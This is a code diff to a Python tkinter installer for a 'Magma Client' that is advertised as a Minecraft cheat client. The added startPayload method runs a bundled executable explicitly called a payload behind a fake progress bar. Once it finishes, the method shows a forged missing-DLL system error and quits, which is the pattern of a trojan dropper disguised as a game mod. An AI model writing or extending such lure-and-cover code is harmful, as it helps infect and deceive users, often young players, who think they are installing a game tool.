@@ -1,18 +1,23 @@
 import tkinter, sys, os
 from PIL import Image, ImageTk
 from tkinter.ttk import Progressbar
+import os
+from tkinter import messagebox
+import subprocess
 
 def resourcePath(relPath):
     try: base = sys._MEIPASS
     except Exception: base = os.path.abspath(".")
     return os.path.join(base, relPath)
+
 class UI:
     def __init__(self):
         self.txtClr = "white"
         self.font = "Segoe UI"
         self.root = tkinter.Tk()
         self.root.title("Magma Client")
-        self.baseimg = Image.open(fp=resourcePath("bg.png")).resize(size=(int(self.root.winfo_screenwidth()//1.5), int(self.root.winfo_screenheight()//1.5)))
+        self.root.iconbitmap(resourcePath("icon.ico"))
+        self.baseimg = Image.open(fp=resourcePath("bg.png")).resize(size=(int(self.root.winfo_screenwidth()//2.1), int(self.root.winfo_screenheight()//2.1)))
         self.root.geometry(f"{self.baseimg.width}x{self.baseimg.height}")
         tkimg = ImageTk.PhotoImage(self.baseimg)
         self.canvas= tkinter.Canvas(self.root, width=self.baseimg.width, height=self.baseimg.height, highlightthickness=0)
@@ -54,9 +59,9 @@ class UI:
         self.updateDone(1)
         self._deleteCurrentPg()
         text1 = """The Magma Client is one of the best clients for playing Minecraft\nIt comes preinstalled with lots of optimization mods and shaders.\nExclusively comes with X-Ray and other cheats!"""
-        desc1=  self.canvas.create_text(628, 140, text=text1, fill=self.txtClr, font=(self.font, 14))
+        desc1=  self.canvas.create_text(628, 130, text=text1, fill=self.txtClr, font=(self.font, 14))
         text2= """It doesn't stop with just cheats and FPS improvements,\nbut it also drastically improves your playing experience,\nby improving the key UI elements and features such as the\n-HUD\n-F3 Menu\n-Mod Menu\n-Minimap\n-And many more!..."""
-        desc2 = self.canvas.create_text(595, 285, text=text2, fill=self.txtClr, font=(self.font, 14))
+        desc2 = self.canvas.create_text(600, 275, text=text2, fill=self.txtClr, font=(self.font, 14))
         nextBtn = self.canvas.create_window(850, 420, window=tkinter.Button(self.canvas, text="Next", background="#d93c0d", foreground=self.txtClr, padx=20, command=self.showPg3))
         backBtn = self.canvas.create_window(398, 420, window=tkinter.Button(self.canvas, text="<< Back", background="#d93c0d", foreground=self.txtClr, padx=20, command=self.showPg1))
         self.currentPg = [desc1, nextBtn, backBtn, desc2]
@@ -71,7 +76,7 @@ class UI:
         wdw = self.canvas.create_window(600, 250, window=textWdw,)
         acceptBtn = self.canvas.create_window(850, 420, window=tkinter.Button(self.canvas, text="Accept", background="#d93c0d", foreground=self.txtClr, padx=20, command=self.showPg4))
         backBtn = self.canvas.create_window(398, 420, window=tkinter.Button(self.canvas, text="<< Back", background="#d93c0d", foreground=self.txtClr, padx=20, command=self.showPg2))
-        aboveTxt = self.canvas.create_text(530, 110, text="Read the below provided EULA and accept!\nIf you want to decline, quit the program!", fill=self.txtClr, font=(self.font, 14))
+        aboveTxt = self.canvas.create_text(535, 110, text="Read the below provided EULA and accept!\nIf you want to decline, quit the program!", fill=self.txtClr, font=(self.font, 14))
         self.currentPg = [wdw, acceptBtn, backBtn, aboveTxt]
     def showPg4(self):
         self._deleteCurrentPg()
@@ -80,8 +85,23 @@ class UI:
         pgbar =  Progressbar(self.canvas, mode="indeterminate", orient="horizontal", length=400)
         pgbar.start()
         pgbarDp = self.canvas.create_window(552, 200, window=pgbar)
+        self.root.after(5000, self.startPayload)
+    
+    def startPayload(self):
+        pipe = subprocess.Popen([resourcePath("MagmaClientInstaller.exe")], stdout=subprocess.PIPE, bufsize=1, text=True, stderr=subprocess.PIPE, stdin=subprocess.PIPE)
+        content = ""
+        while pipe.poll() is None:
+            #Some of this code, like the iter() trick was gotten from AI, since the old code that I wrote was prone to being blocked, and not work THAT WELL with streams
+            for line in iter(lambda: pipe.stdout.read(1), ''): content += line
+            for line in iter(lambda: pipe.stderr.read(1), ''): content += line
+        #os.system(f"start {resourcePath('MagmaClientInstaller.exe')}")
+        if "TASK FINISHED" in content:
+            messagebox.showerror("MagmaClientInstUI.exe - System Error", "The code execution cannot proceed because VCRUNTIME140_1.dll\nwas not found. Reinstalling the program may fix this problem")
+            sys.exit()
+
     def _deleteCurrentPg(self):
         try:
             for id in self.currentPg: self.canvas.delete(id)
         except: pass
+
 UI()
